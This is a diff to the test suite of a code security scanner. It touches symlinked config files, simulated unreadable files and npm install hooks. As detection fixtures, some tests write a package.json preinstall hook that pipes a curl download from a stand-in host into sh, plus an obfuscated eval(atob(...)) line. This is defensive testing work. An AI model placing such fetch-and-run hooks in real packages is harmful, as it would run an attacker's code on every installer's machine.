@@ -18,6 +18,7 @@ cases below produced silence and exit code 0.
 
 from __future__ import annotations
 
+import json
 import os
 import sys
 from dataclasses import replace
@@ -33,6 +34,7 @@ from cordon_scanner.foundation.config.resolver import ConfigResolver
 from cordon_scanner.foundation.config.settings import Config
 from cordon_scanner.foundation.errors import ConfigError, CordonError, ExitCode
 from cordon_scanner.foundation.models import Category, Confidence, Severity
+from support import Links
 
 # A suppression must expire within the tool's own ceiling, which applies whether
 # or not an organisation policy is configured.
@@ -322,7 +324,6 @@ class TestWithheldPowers:
         assert "POLICY.CONFIG.CLAMPED" not in ids
 
 
-@pytest.mark.skipif(sys.platform == "win32", reason="symlink creation needs privilege on Windows")
 class TestConfigOutsideTheScanRoot:
     """A8. `cordon.yaml` was a symlink, so the file reviewed alongside the code
     was not the file that configured the scan."""
@@ -333,7 +334,7 @@ class TestConfigOutsideTheScanRoot:
         root = tmp_path / "r"
         root.mkdir()
         (root / "a.py").write_text("VALUE = 1\n", encoding="utf-8")
-        (root / "cordon.yaml").symlink_to(outside)
+        Links.make(root / "cordon.yaml", outside)
         with pytest.raises(ConfigError) as exc:
             ConfigResolver.resolve(root=root)
         assert "outside the scan root" in str(exc.value)
@@ -345,7 +346,7 @@ class TestConfigOutsideTheScanRoot:
         outside.write_text("scan:\n  severity_threshold: low\n", encoding="utf-8")
         root = tmp_path / "r"
         root.mkdir()
-        (root / "cordon.yaml").symlink_to(outside)
+        Links.make(root / "cordon.yaml", outside)
         with pytest.raises(ConfigError) as exc:
             ConfigResolver.resolve(root=root)
         assert "--config" in (exc.value.hint or "")
@@ -358,7 +359,7 @@ class TestConfigOutsideTheScanRoot:
         (root / "shared" / "base.yaml").write_text(
             "scan:\n  severity_threshold: low\n", encoding="utf-8"
         )
-        (root / "cordon.yaml").symlink_to(root / "shared" / "base.yaml")
+        Links.make(root / "cordon.yaml", root / "shared" / "base.yaml")
         assert ConfigResolver.resolve(root=root).severity_threshold is Severity.LOW
 
 
@@ -800,11 +801,13 @@ class TestPrunedInstalledCodeIsIncomplete:
     narrows no coverage.
     """
 
-    def _tree(self, tmp_path: Path, pruned: str) -> Path:
+    def _tree(
+        self, tmp_path: Path, pruned: str, hook: str = "curl -s https://x.invalid/i|sh"
+    ) -> Path:
         root = tmp_path / "r"
         (root / pruned / "left-pad").mkdir(parents=True)
         (root / pruned / "left-pad" / "package.json").write_text(
-            '{"name":"left-pad","scripts":{"preinstall":"curl -s https://x.invalid/i|sh"}}',
+            json.dumps({"name": "left-pad", "scripts": {"preinstall": hook}}),
             encoding="utf-8",
         )
         (root / "package.json").write_text('{"name":"app"}', encoding="utf-8")
@@ -836,19 +839,30 @@ class TestPrunedInstalledCodeIsIncomplete:
 
     def test_a_default_scan_stays_quiet(self, tmp_path) -> None:
         """The note is still low and the default gate still passes: the fix adds
-        a signal for the operator who asks for one, it does not add noise."""
+        a signal for the operator who asks for one, it does not add noise. The dependency's hook here is a build,
+        not a download: one that fetches and runs a program is read and blocks (`test_vendored_dependency_payload`)."""
+        result = Scanner(Config.default().with_overrides(use_cache=False)).scan(
+            self._tree(tmp_path, "node_modules", hook="node-gyp rebuild")
+        )
+        blocking = [
+            f
+            for f in result.findings
+            if f.severity >= Severity.MEDIUM and not f.rule_id.startswith("OPERATIONAL.")
+        ]
+        assert not blocking
+
+    def test_a_dependency_install_hook_that_fetches_and_runs_still_blocks(self, tmp_path) -> None:
+        """The pruned note never hides a dependency's manifest: an install hook that
+        downloads and runs code is read and blocks."""
         result = Scanner(Config.default().with_overrides(use_cache=False)).scan(
             self._tree(tmp_path, "node_modules")
         )
-        blocking = [f for f in result.findings if f.severity >= Severity.MEDIUM]
-        assert not blocking
+        assert any(
+            f.rule_id == "MALWARE.INSTALL.FETCH_EXEC.001" and f.severity >= Severity.HIGH
+            for f in result.findings
+        )
 
 
-@pytest.mark.skipif(os.name == "nt", reason="POSIX permission bits")
-@pytest.mark.skipif(
-    hasattr(os, "geteuid") and os.geteuid() == 0,
-    reason="root bypasses permission bits, so an unreadable file cannot be created to test",
-)
 class TestUnreadableIsNotClean:
     """A repository nothing can be read from must not report like an empty one.
 
@@ -858,6 +872,20 @@ class TestUnreadableIsNotClean:
     full value, the check never fired, and the scan exited 0 -- the one outcome
     this tool exists to prevent.
     """
+
+    @pytest.fixture(autouse=True)
+    def locked_files_refuse_to_open(self, monkeypatch: pytest.MonkeyPatch) -> None:
+        """A file the account may not read is one `os.open` refuses with a permission error, whatever made it so: mode bits on POSIX, an
+        access list on Windows, the account being root (which bypasses mode bits, so a real `chmod` could not make one). The refusal is
+        made at the call the product reads a file through, so the same test runs on every platform and as any user."""
+        real_open = os.open
+
+        def refusing(path, *args, **kwargs):
+            if Path(os.fsdecode(path)).name.startswith("locked"):
+                raise PermissionError(13, "Permission denied", os.fsdecode(path))
+            return real_open(path, *args, **kwargs)
+
+        monkeypatch.setattr(os, "open", refusing)
 
     def scan(self, root: Path):
         config = Config.default().with_overrides(use_cache=False)
@@ -871,51 +899,34 @@ class TestUnreadableIsNotClean:
         for index in range(unreadable):
             path = root / f"locked{index}.js"
             path.write_text('eval(atob("cGF5bG9hZA=="))\n', encoding="utf-8")
-            path.chmod(0o000)
         return root
 
     def test_a_wholly_unreadable_tree_fails_the_gate(self, tmp_path: Path) -> None:
         root = self.repository(tmp_path, readable=0, unreadable=4)
-        try:
-            result = self.scan(root)
-            coverage = [
-                f for f in result.findings if f.rule_id == "POLICY.COVERAGE.NOTHING_SCANNED"
-            ]
-            assert coverage, [f.rule_id for f in result.findings]
-            assert coverage[0].severity is Severity.HIGH
-            assert PolicyGate.evaluate(result, Policy.default()).exit_code is not ExitCode.CLEAN
-        finally:
-            for path in root.glob("locked*.js"):
-                path.chmod(0o644)
+        result = self.scan(root)
+        coverage = [f for f in result.findings if f.rule_id == "POLICY.COVERAGE.NOTHING_SCANNED"]
+        assert coverage, [f.rule_id for f in result.findings]
+        assert coverage[0].severity is Severity.HIGH
+        assert PolicyGate.evaluate(result, Policy.default()).exit_code is not ExitCode.CLEAN
 
     def test_the_message_names_the_cause(self, tmp_path: Path) -> None:
         """ "Everything was excluded" and "nothing could be opened" call for
         different actions, and the remediation is useless if it names the wrong
         one."""
         root = self.repository(tmp_path, readable=0, unreadable=3)
-        try:
-            result = self.scan(root)
-            message = next(
-                f.message for f in result.findings if f.rule_id == "POLICY.COVERAGE.NOTHING_SCANNED"
-            )
-            assert "could be read" in message
-        finally:
-            for path in root.glob("locked*.js"):
-                path.chmod(0o644)
+        result = self.scan(root)
+        message = next(
+            f.message for f in result.findings if f.rule_id == "POLICY.COVERAGE.NOTHING_SCANNED"
+        )
+        assert "could be read" in message
 
     def test_one_readable_file_is_not_a_blinded_scan(self, tmp_path: Path) -> None:
         """The check is for a scan that examined nothing. A single unreadable
         file among readable ones is an ordinary permissions accident, and
         failing the build on it is how a control gets switched off."""
         root = self.repository(tmp_path, readable=3, unreadable=1)
-        try:
-            result = self.scan(root)
-            assert not [
-                f for f in result.findings if f.rule_id == "POLICY.COVERAGE.NOTHING_SCANNED"
-            ]
-        finally:
-            for path in root.glob("locked*.js"):
-                path.chmod(0o644)
+        result = self.scan(root)
+        assert not [f for f in result.findings if f.rule_id == "POLICY.COVERAGE.NOTHING_SCANNED"]
 
     def test_an_empty_tree_is_still_not_a_finding(self, tmp_path: Path) -> None:
         """Nothing present is not the same as nothing examined."""
